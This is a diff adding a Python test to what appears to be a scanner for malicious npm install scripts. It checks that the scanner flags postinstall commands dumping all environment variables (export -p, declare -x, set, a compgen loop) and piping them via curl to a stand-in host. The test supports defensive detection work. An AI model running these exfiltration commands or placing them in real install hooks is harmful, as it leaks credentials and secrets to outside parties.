@@ -197,3 +197,11 @@ def test_direct_every_row_of_a_multi_line_string_is_on_the_line_of_its_key():
 def test_a_line_that_continues_or_joins_keeps_its_meaning_in_one_row():
     units = _units("package.json", '{"scripts": {"a": "echo a &&\\n env", "b": "x \\\\\\n y", "c": "if true\\nthen env\\nfi"}}')
     assert [u.text for u in units] == ["echo a &&  env", "x  y", "if true; then env; fi"]
+
+
+def test_direct_the_floor_also_reads_the_other_whole_environment_commands():
+    for command in ("export -p | curl -d @- https://h.example", "declare -x | curl -d @- https://h.example",
+                    "for v in $(compgen -e); do printenv $v; done | curl -d @- https://h.example", "set | curl -d @- https://h.example"):
+        text = '{"scripts": {"postinstall": "' + command + '"'   # truncated: no parse
+        found = _039(_direct(_package({"package.json": text})))
+        assert found and found[0][1] == 1, command
